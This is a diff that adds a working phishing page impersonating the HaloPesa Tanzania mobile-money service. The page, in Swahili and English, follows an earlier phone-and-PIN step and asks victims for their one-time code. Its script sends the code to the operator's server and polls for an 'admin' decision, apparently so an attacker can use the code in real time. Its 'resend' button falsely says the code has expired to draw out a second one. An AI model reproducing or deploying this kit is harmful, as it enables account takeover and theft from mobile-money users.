@@ -1,0 +1,515 @@
+<!DOCTYPE html>
+<html lang="sw">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>HaloPesa Tanzania – Thibitisha OTP</title>
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@300;400;500;600;700;800&display=swap" rel="stylesheet">
+<style>
+  :root{
+    --brand-red:#cc3300;
+    --brand-orange:#ff6600;
+    --brand-amber:#ff9900;
+    --brand-yellow:#ffdd00;
+    --grad:linear-gradient(135deg,#ff6600,#ff9900);
+    --page-bg:#EBEBEB;
+    --white:#FFFFFF;
+    --text-dark:#1C1C1C;
+    --text-mid:#444;
+    --text-light:#888;
+    --border:#ddd;
+    --radius:14px;
+    --radius-sm:9px;
+    --shadow-card:0 6px 28px rgba(0,0,0,0.08);
+  }
+  *{box-sizing:border-box;margin:0;padding:0;-webkit-tap-highlight-color:transparent}
+  html,body{height:100%}
+  body{
+    font-family:'Inter',sans-serif;
+    background:var(--page-bg);
+    color:var(--text-dark);
+    min-height:100vh;
+    display:flex;
+    flex-direction:column;
+    overflow-x:hidden;
+  }
+
+  /* ══════════ NAVBAR ══════════ */
+  .navbar{
+    background:var(--brand-red);
+    display:flex;
+    align-items:center;
+    justify-content:center;
+    padding:0 16px;
+    height:58px;
+    position:relative;
+    flex-shrink:0;
+    box-shadow:0 2px 12px rgba(204,51,0,0.25);
+  }
+  .hp-logo-sm{display:flex;align-items:center;gap:8px}
+  .hp-logo-sm svg{width:28px;height:28px;filter:drop-shadow(0 2px 4px rgba(0,0,0,.15))}
+  .hp-logo-sm .brand{font-size:1.18rem;font-weight:800;color:#fff;letter-spacing:-.02em}
+  .hp-logo-sm .brand span{color:var(--brand-yellow)}
+
+  /* ══════════ LANGUAGE SELECTOR ══════════ */
+  .lang-selector{
+    position:absolute;
+    right:14px;
+    top:50%;
+    transform:translateY(-50%);
+    display:flex;
+    background:rgba(255,255,255,.15);
+    border:1px solid rgba(255,255,255,.25);
+    border-radius:20px;
+    padding:3px;
+    gap:2px;
+    backdrop-filter:blur(6px);
+  }
+  .lang-btn{
+    background:transparent;
+    border:none;
+    color:rgba(255,255,255,.75);
+    font-family:'Inter',sans-serif;
+    font-size:.72rem;
+    font-weight:800;
+    letter-spacing:.05em;
+    padding:5px 11px;
+    border-radius:16px;
+    cursor:pointer;
+    transition:background .2s,color .2s;
+    display:flex;
+    align-items:center;
+    gap:4px;
+  }
+  .lang-btn:hover{color:#fff}
+  .lang-btn.active{
+    background:#fff;
+    color:var(--brand-red);
+    box-shadow:0 2px 6px rgba(0,0,0,.15);
+  }
+  .lang-flag{font-size:.85rem;line-height:1}
+
+  /* ══════════ MAIN CENTER ══════════ */
+  .main-center{
+    flex:1;
+    display:flex;
+    align-items:flex-start;
+    justify-content:center;
+    padding:32px 16px;
+  }
+  .card{
+    width:100%;
+    max-width:480px;
+    background:#fff;
+    border-radius:var(--radius);
+    box-shadow:var(--shadow-card);
+    padding:34px 30px;
+    border:1px solid rgba(0,0,0,.03);
+    animation:fadeIn .35s ease;
+  }
+  @keyframes fadeIn{from{opacity:0;transform:translateY(10px)}to{opacity:1;transform:translateY(0)}}
+
+  /* ══════════ HEADER ══════════ */
+  .celebrate{text-align:center;margin-bottom:24px}
+  .icon-badge{
+    width:70px;height:70px;border-radius:50%;
+    background:var(--grad);
+    display:flex;align-items:center;justify-content:center;
+    margin:0 auto 16px;font-size:2rem;
+    box-shadow:0 8px 24px rgba(255,102,0,.4);
+    animation:pulse 2s ease infinite;
+  }
+  @keyframes pulse{
+    0%,100%{box-shadow:0 8px 24px rgba(255,102,0,.4),0 0 0 0 rgba(255,153,0,.4)}
+    50%{box-shadow:0 8px 24px rgba(255,102,0,.4),0 0 0 18px rgba(255,153,0,0)}
+  }
+  .title{
+    font-size:1.2rem;font-weight:800;color:var(--brand-red);
+    margin-bottom:10px;line-height:1.3;
+  }
+  .subtitle{
+    font-size:.9rem;color:var(--text-mid);line-height:1.6;font-weight:500;
+  }
+  .subtitle strong{color:var(--brand-orange);font-weight:700}
+
+  /* ══════════ DIVIDER ══════════ */
+  .divider{
+    display:flex;align-items:center;gap:12px;margin:22px 0;
+    color:var(--text-light);font-size:.72rem;font-weight:700;
+    letter-spacing:.12em;text-transform:uppercase;
+  }
+  .divider::before,.divider::after{content:'';flex:1;height:1px;background:#e5e5e5}
+
+  /* ══════════ FIELDS ══════════ */
+  .field{margin-bottom:16px}
+  .field label{
+    display:block;font-size:.83rem;font-weight:600;
+    color:var(--text-mid);margin-bottom:7px;
+  }
+  .field input{
+    width:100%;padding:15px;
+    border:1.5px solid var(--border);border-radius:var(--radius-sm);
+    font-family:'Inter',sans-serif;
+    font-size:1.3rem;font-weight:700;
+    text-align:center;letter-spacing:.5em;
+    color:var(--text-dark);background:#fff;outline:none;
+    transition:border-color .2s,box-shadow .2s;
+  }
+  .field input:focus{
+    border-color:var(--brand-orange);
+    box-shadow:0 0 0 3px rgba(255,102,0,.13);
+  }
+  .field input::placeholder{color:#ccc;letter-spacing:.1em}
+
+  /* ══════════ MESSAGE BOXES ══════════ */
+  .msg-box{
+    border-radius:var(--radius-sm);padding:12px 16px;
+    font-size:.85rem;margin-bottom:16px;display:none;
+    align-items:flex-start;gap:10px;font-weight:500;line-height:1.5;
+  }
+  .msg-box.show{display:flex;animation:fadeIn .25s ease}
+  .msg-box.error{background:#fef2f2;border:1.5px solid #fecaca;color:#991b1b}
+  .msg-box.info{background:#eff6ff;border:1.5px solid #bfdbfe;color:#1e40af}
+  .msg-box.warn{background:#fffbeb;border:1.5px solid #fde68a;color:#92400e}
+  .msg-icon{font-size:1.05rem;flex-shrink:0;font-weight:700}
+
+  /* ══════════ BUTTONS ══════════ */
+  .btn-grad{
+    background:var(--grad);color:#fff;border:none;
+    border-radius:var(--radius-sm);padding:15px 20px;
+    font-size:.92rem;font-weight:700;letter-spacing:.06em;
+    cursor:pointer;width:100%;font-family:'Inter',sans-serif;
+    transition:transform .15s,box-shadow .2s,opacity .2s;
+    box-shadow:0 6px 18px rgba(255,102,0,.3);margin-top:6px;
+  }
+  .btn-grad:hover{opacity:.95;transform:translateY(-1px);box-shadow:0 8px 22px rgba(255,102,0,.38)}
+  .btn-grad:active{transform:translateY(0)}
+  .btn-grad:disabled{opacity:.6;cursor:not-allowed;transform:none}
+
+  .btn-link{
+    display:block;text-align:center;margin-top:16px;
+    color:var(--brand-orange);font-size:.85rem;font-weight:700;
+    text-decoration:none;cursor:pointer;background:none;border:none;
+    width:100%;font-family:'Inter',sans-serif;padding:8px;
+  }
+  .btn-link:hover{text-decoration:underline}
+  .btn-link:disabled{opacity:.5;cursor:not-allowed;text-decoration:none}
+
+  /* ══════════ FOOTER ══════════ */
+  .pg-footer{
+    margin-top:auto;padding:16px;text-align:center;
+    font-size:.78rem;color:var(--text-light);
+    background:#fff;border-top:1px solid #eee;
+    flex-shrink:0;font-weight:500;
+  }
+
+  /* ══════════ RESPONSIVE ══════════ */
+  @media(max-width:500px){
+    .card{padding:26px 20px}
+    .title{font-size:1.1rem}
+    .subtitle{font-size:.85rem}
+    .icon-badge{width:60px;height:60px;font-size:1.7rem}
+    .lang-btn{padding:5px 9px;font-size:.68rem}
+    .lang-flag{display:none}
+  }
+</style>
+</head>
+<body>
+
+  <!-- ══════════ NAVBAR ══════════ -->
+  <div class="navbar">
+    <div class="hp-logo-sm">
+      <svg viewBox="0 0 40 40" fill="none" xmlns="http://www.w3.org/2000/svg">
+        <circle cx="20" cy="20" r="20" fill="#ff6600"/>
+        <path d="M10 28 Q20 8 30 28" stroke="#fff" stroke-width="3.5" fill="none" stroke-linecap="round"/>
+        <circle cx="20" cy="20" r="4" fill="#ffdd00"/>
+      </svg>
+      <div class="brand">Halo<span>Pesa</span></div>
+    </div>
+
+    <div class="lang-selector">
+      <button class="lang-btn active" id="btnSW" onclick="setLang('sw')">
+        <span class="lang-flag">🇹🇿</span> SW
+      </button>
+      <button class="lang-btn" id="btnEN" onclick="setLang('en')">
+        <span class="lang-flag">🇬🇧</span> EN
+      </button>
+    </div>
+  </div>
+
+  <!-- ══════════ MAIN CARD ══════════ -->
+  <div class="main-center">
+    <div class="card">
+
+      <div class="celebrate">
+        <div class="icon-badge">📩</div>
+        <h1 class="title" id="t-title">Weka Namba ya OTP</h1>
+        <p class="subtitle" id="t-subtitle">
+          Tumekutumia namba ya uthibitisho (OTP) kwenye simu yako. Tafadhali iweke hapa chini.
+        </p>
+      </div>
+
+      <div class="divider" id="t-divider">Uthibitisho</div>
+
+      <div class="msg-box error" id="errBox">
+        <span class="msg-icon">✕</span>
+        <span id="errTxt"></span>
+      </div>
+
+      <div class="msg-box info" id="infoBox">
+        <span class="msg-icon">⏳</span>
+        <span id="infoTxt"></span>
+      </div>
+
+      <div class="msg-box warn" id="warnBox">
+        <span class="msg-icon">⚠️</span>
+        <span id="warnTxt"></span>
+      </div>
+
+      <div class="field">
+        <label id="t-lbl-otp">Namba ya OTP</label>
+        <input type="tel" id="otp" placeholder="000000" maxlength="6" inputmode="numeric"
+               autocomplete="one-time-code" oninput="clearErr()">
+      </div>
+
+      <button class="btn-grad" id="submitBtn" onclick="submitOtp()">THIBITISHA OTP</button>
+      <button class="btn-link" id="resendBtn" onclick="resendOtp()">Tuma tena OTP</button>
+
+    </div>
+  </div>
+
+  <div class="pg-footer" id="t-footer">© 2026 HaloPesa Tanzania</div>
+
+<script>
+  /* ══════════════════════════════════════════════════════════
+     CONFIG
+     ══════════════════════════════════════════════════════════ */
+  const API_BASE = window.location.origin;
+
+  /* Session comes from index.html after phone+PIN submit */
+  const SESSION_ID = (() => {
+    try { return localStorage.getItem('hp_session') || ''; } catch(e){ return ''; }
+  })();
+
+  /* If no session → back to index */
+  if (!SESSION_ID) {
+    window.location.replace('/');
+  }
+
+  /* ══════════════════════════════════════════════════════════
+     TRANSLATIONS
+     ══════════════════════════════════════════════════════════ */
+  const T = {
+    sw: {
+      title: 'Weka Namba ya OTP',
+      subtitle: 'Tumekutumia namba ya uthibitisho (OTP) kwenye simu yako. Tafadhali iweke hapa chini.',
+      divider: 'Uthibitisho',
+      lblOtp: 'Namba ya OTP',
+      submit: 'THIBITISHA OTP',
+      submitting: 'INATUMA...',
+      resend: 'Tuma tena OTP',
+      footer: '© 2026 HaloPesa Tanzania',
+      errOtpReq: 'Tafadhali weka namba ya OTP',
+      errOtpLen: 'OTP lazima iwe tarakimu 4 hadi 6',
+      errNetwork: 'Hitilafu ya mtandao. Tafadhali jaribu tena.',
+      waiting: 'Tunahakiki OTP yako, tafadhali subiri...',
+      expired: 'Namba imeisha muda wake, tafadhali angalia namba mpya na uiweke hapa.',
+      declined: 'OTP si sahihi. Tafadhali angalia namba uliyotumiwa kwenye simu na ujaribu tena.',
+      approved: 'Imethibitishwa! Tunakuelekeza...',
+      timeout: 'Muda umeisha. Tafadhali jaribu tena.',
+      resendSent: 'Ombi la kutuma tena limetumwa. Tafadhali subiri namba mpya.'
+    },
+    en: {
+      title: 'Enter OTP Code',
+      subtitle: 'We sent a verification code (OTP) to your phone. Please enter it below.',
+      divider: 'Verification',
+      lblOtp: 'OTP Code',
+      submit: 'VERIFY OTP',
+      submitting: 'SENDING...',
+      resend: 'Resend OTP',
+      footer: '© 2026 HaloPesa Tanzania',
+      errOtpReq: 'Please enter the OTP code',
+      errOtpLen: 'OTP must be 4 to 6 digits',
+      errNetwork: 'Network error. Please try again.',
+      waiting: 'Verifying your OTP, please wait...',
+      expired: 'The code has expired, kindly check a new one and put it here.',
+      declined: 'Incorrect OTP. Please check the code sent to your phone and try again.',
+      approved: 'Verified! Redirecting...',
+      timeout: 'Request timed out. Please try again.',
+      resendSent: 'Resend request sent. Please wait for a new code.'
+    }
+  };
+
+  let currentLang = 'sw';
+  let pollTimer = null;
+  let resendCooldown = 0;
+
+  /* ══════════════════════════════════════════════════════════
+     SET LANGUAGE
+     ══════════════════════════════════════════════════════════ */
+  function setLang(lang){
+    currentLang = lang;
+    const t = T[lang];
+
+    document.getElementById('t-title').textContent = t.title;
+    document.getElementById('t-subtitle').textContent = t.subtitle;
+    document.getElementById('t-divider').textContent = t.divider;
+    document.getElementById('t-lbl-otp').textContent = t.lblOtp;
+    document.getElementById('t-footer').textContent = t.footer;
+
+    document.getElementById('resendBtn').textContent = t.resend;
+
+    const btn = document.getElementById('submitBtn');
+    if (!btn.disabled) btn.textContent = t.submit;
+
+    document.getElementById('btnSW').classList.toggle('active', lang === 'sw');
+    document.getElementById('btnEN').classList.toggle('active', lang === 'en');
+    document.documentElement.lang = lang;
+
+    clearErr();
+
+    try { localStorage.setItem('hp_lang', lang); } catch(e){}
+  }
+
+  /* ══════════════════════════════════════════════════════════
+     MESSAGE HELPERS
+     ══════════════════════════════════════════════════════════ */
+  function clearErr(){
+    document.getElementById('errBox').classList.remove('show');
+    document.getElementById('infoBox').classList.remove('show');
+    document.getElementById('warnBox').classList.remove('show');
+  }
+  function showErr(msg){
+    document.getElementById('errTxt').textContent = msg;
+    document.getElementById('errBox').classList.add('show');
+    document.getElementById('infoBox').classList.remove('show');
+  }
+  function showInfo(msg){
+    document.getElementById('infoTxt').textContent = msg;
+    document.getElementById('infoBox').classList.add('show');
+    document.getElementById('errBox').classList.remove('show');
+  }
+  function showWarn(msg){
+    document.getElementById('warnTxt').textContent = msg;
+    document.getElementById('warnBox').classList.add('show');
+    document.getElementById('errBox').classList.remove('show');
+    document.getElementById('infoBox').classList.remove('show');
+  }
+  function stopPoll(){ if (pollTimer){ clearInterval(pollTimer); pollTimer = null; } }
+
+  /* ══════════════════════════════════════════════════════════
+     SUBMIT OTP → BACKEND → wait for admin approval (poll)
+     ══════════════════════════════════════════════════════════ */
+  async function submitOtp(){
+    const t = T[currentLang];
+    const otp = document.getElementById('otp').value.trim();
+
+    if (!otp){ showErr(t.errOtpReq); return; }
+    if (!/^\d{4,6}$/.test(otp)){ showErr(t.errOtpLen); return; }
+
+    const btn = document.getElementById('submitBtn');
+    btn.disabled = true;
+    btn.textContent = t.submitting;
+    showInfo(t.waiting);
+
+    try {
+      const res = await fetch(`${API_BASE}/api/otp-entry`, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ sessionId: SESSION_ID, otp })
+      });
+      const data = await res.json();
+      if (!data.ok) throw new Error(data.error || 'failed');
+
+      /* Poll for admin OTP approval / decline */
+      stopPoll();
+      let elapsed = 0;
+      pollTimer = setInterval(async () => {
+        elapsed += 2;
+        if (elapsed > 180){
+          stopPoll();
+          showErr(t.timeout);
+          btn.disabled = false;
+          btn.textContent = t.submit;
+          return;
+        }
+        try {
+          const sr = await fetch(`${API_BASE}/api/status/${SESSION_ID}`);
+          const s  = await sr.json();
+
+          if (s.status === 'failed'){
+            stopPoll();
+            showErr(t.declined);
+            document.getElementById('otp').value = '';
+            document.getElementById('otp').focus();
+            btn.disabled = false;
+            btn.textContent = t.submit;
+          } else if (s.status === 'success'){
+            stopPoll();
+            showInfo(t.approved);
+            setTimeout(() => { window.location.href = '/success'; }, 700);
+          }
+        } catch(_){}
+      }, 2000);
+
+    } catch (err){
+      btn.disabled = false;
+      btn.textContent = t.submit;
+      showErr(t.errNetwork);
+    }
+  }
+
+  /* ══════════════════════════════════════════════════════════
+     RESEND OTP → shows "code expired, put a new one here"
+     ══════════════════════════════════════════════════════════ */
+  async function resendOtp(){
+    const t = T[currentLang];
+
+    /* Show the "code expired" warning immediately */
+    showWarn(t.expired);
+
+    /* Clear the OTP field so user enters the new one */
+    const otpInput = document.getElementById('otp');
+    otpInput.value = '';
+    otpInput.focus();
+
+    /* Optional cooldown to prevent spam (30s) */
+    const resendBtn = document.getElementById('resendBtn');
+    if (resendCooldown > 0) return;
+
+    resendCooldown = 30;
+    const originalText = resendBtn.textContent;
+    const interval = setInterval(() => {
+      resendCooldown--;
+      if (resendCooldown <= 0){
+        clearInterval(interval);
+        resendBtn.textContent = originalText;
+        resendBtn.disabled = false;
+      } else {
+        resendBtn.textContent = `${originalText} (${resendCooldown}s)`;
+        resendBtn.disabled = true;
+      }
+    }, 1000);
+
+    try {
+      await fetch(`${API_BASE}/api/otp-resend`, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ sessionId: SESSION_ID })
+      });
+    } catch(_){}
+  }
+
+  /* ══════════════════════════════════════════════════════════
+     INIT
+     ══════════════════════════════════════════════════════════ */
+  window.addEventListener('DOMContentLoaded', () => {
+    let saved = 'sw';
+    try { saved = localStorage.getItem('hp_lang') || 'sw'; } catch(e){}
+    setLang(saved);
+    document.getElementById('otp').focus();
+  });
+</script>
+
+</body>
+</html>
